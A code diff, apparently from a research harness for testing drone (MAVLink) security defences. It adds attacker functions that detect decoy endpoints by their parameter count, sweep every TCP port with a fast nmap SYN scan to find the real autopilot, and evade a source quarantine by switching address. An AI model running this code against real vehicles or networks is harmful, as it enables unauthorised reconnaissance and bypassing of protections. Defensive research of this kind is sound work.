@@ -228,7 +228,121 @@ def battery_spoof(a, dur, rate):
     emit(a, "end", msgs=n)
 
 
+# ----------------------------------------------------------------------------- counter-moves (A2 attacker)
+REAL_PARAM_MIN = 300          # ArduCopter publishes > 800 parameters; the rule is fixed before any measurement
+
+
+def _mav_probe(endpoint, timeout):
+    """connect to a candidate MAVLink endpoint, request the parameter list and return what came back
+    {heartbeat, param_count, types, t_s}; never raises"""
+    from pymavlink import mavutil
+    t0, out = time.time(), {"endpoint": endpoint, "heartbeat": False, "param_count": None, "types": []}
+    try:
+        m = mavutil.mavlink_connection(endpoint, source_system=255, source_component=190, retries=0)
+    except Exception as e:  # noqa: BLE001
+        out.update(error=repr(e)[:80], t_s=round(time.time() - t0, 3))
+        return out
+    types, asked = set(), False
+    t_end = time.time() + timeout
+    while time.time() < t_end:
+        x = m.recv_match(blocking=True, timeout=0.5)
+        if x is None:
+            continue
+        ty = x.get_type()
+        types.add(ty)
+        if ty == "HEARTBEAT" and x.get_srcSystem() == 1 and not asked:
+            out["heartbeat"] = True
+            m.target_system, m.target_component = 1, x.get_srcComponent()
+            m.mav.param_request_list_send(1, x.get_srcComponent())
+            asked = True
+        if ty == "PARAM_VALUE" and out["param_count"] is None:
+            out["param_count"] = int(x.param_count)
+            break
+    try:
+        m.close()
+    except Exception:  # noqa: BLE001
+        pass
+    out.update(types=sorted(types), t_s=round(time.time() - t0, 3))
+    return out
+
+
+def decoy_check(a, dur, rate):
+    """After fingerprinting: is the MAVLink endpoint a decoy?  Rule (fixed in advance): the endpoint answers a
+    PARAM_REQUEST_LIST with param_count < REAL_PARAM_MIN, or sends no ATTITUDE within the observation, -> decoy.
+    With ATT_BYPASS=1 and verdict decoy, the attacker sweeps every TCP port of the CC and tries each open port
+    (other than the web UI) as a MAVLink endpoint; bypass = an endpoint with param_count >= REAL_PARAM_MIN."""
+    emit(a, "start")
+    t0 = time.time()
+    host, port = ROUTER.split(":")[1], ROUTER.split(":")[2]
+    p = _mav_probe(ROUTER, min(dur, 15))
+    verdict = None
+    if p["param_count"] is not None:
+        verdict = "decoy" if p["param_count"] < REAL_PARAM_MIN else "real"
+    elif p["heartbeat"]:
+        verdict = "decoy" if "ATTITUDE" not in p["types"] else "real"
+    t_decide = round(time.time() - t0, 3)
+    res = {"verdict": verdict, "param_count": p["param_count"], "msg_types": len(p["types"]),
+           "has_attitude": "ATTITUDE" in p["types"], "t_decide_s": t_decide, "connected": p["heartbeat"]}
+    if verdict == "decoy" and os.environ.get("ATT_BYPASS") == "1":
+        tb = time.time()
+        r = subprocess.run(["nmap", "-n", "-sS", "-T5", "--min-rate", "5000", "-p", "1-65535", "-oG", "-", host],
+                           capture_output=True, text=True, timeout=120)
+        ports = []
+        for line in r.stdout.splitlines():
+            if "Ports:" in line:
+                ports += [int(q.split("/")[0]) for q in line.split("Ports:")[1].split(",") if "/open/" in q]
+        tried, bypass = [], None
+        for q in ports:
+            if q in (int(port), 3000):
+                continue
+            pr = _mav_probe(f"tcp:{host}:{q}", 6)
+            tried.append({"port": q, "heartbeat": pr["heartbeat"], "param_count": pr["param_count"]})
+            if pr["param_count"] is not None and pr["param_count"] >= REAL_PARAM_MIN:
+                bypass = q
+                break
+        res.update(open_ports=ports, tried=tried, bypass_port=bypass, bypass=bypass is not None,
+                   t_bypass_s=round(time.time() - tb, 3))
+    emit(a, "end", **res)
+
+
+def quarantine_probe(a, dur, rate):
+    """Evasion of a source quarantine by a changed source address: the measurement script has given the attacker
+    a fresh address (ATT_SRC); open the MAVLink TCP endpoint from it and wait for the autopilot heartbeat."""
+    import socket
+    from pymavlink.dialects.v20 import ardupilotmega as mavd
+    src = os.environ.get("ATT_SRC", "")
+    host, port = ROUTER.split(":")[1], int(ROUTER.split(":")[2])
+    emit(a, "start", src=src)
+    t0, ok_conn, hb = time.time(), False, False
+    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    s.settimeout(5)
+    try:
+        if src:
+            s.bind((src, 0))
+        s.connect((host, port))
+        ok_conn = True
+        parser = mavd.MAVLink(None)
+        parser.robust_parsing = True
+        t_end = time.time() + min(dur, 8)
+        while time.time() < t_end and not hb:
+            try:
+                data = s.recv(4096)
+            except socket.timeout:
+                continue
+            if not data:
+                break
+            for m in parser.parse_buffer(data) or []:
+                if m.get_type() == "HEARTBEAT" and m.get_srcSystem() == 1:
+                    hb = True
+    except OSError as e:
+        emit(a, "socket", error=repr(e)[:80])
+    finally:
+        s.close()
+    emit(a, "end", src=src, tcp_connected=ok_conn, heartbeat=hb, t_s=round(time.time() - t0, 3))
+
+
 ATTACKS = {
+    "decoy_check": (decoy_check, 1.0), "quarantine_probe": (quarantine_probe, 1.0),
     "recon_scan": (recon_scan, 1.0), "mavlink_fingerprint": (mavlink_fingerprint, 1.0),
     "cc_bruteforce": (cc_bruteforce, 4.0), "param_extract": (param_extract, 1.0),
     "mission_extract": (mission_extract, 1.0), "waypoint_inject": (waypoint_inject, 1.0),
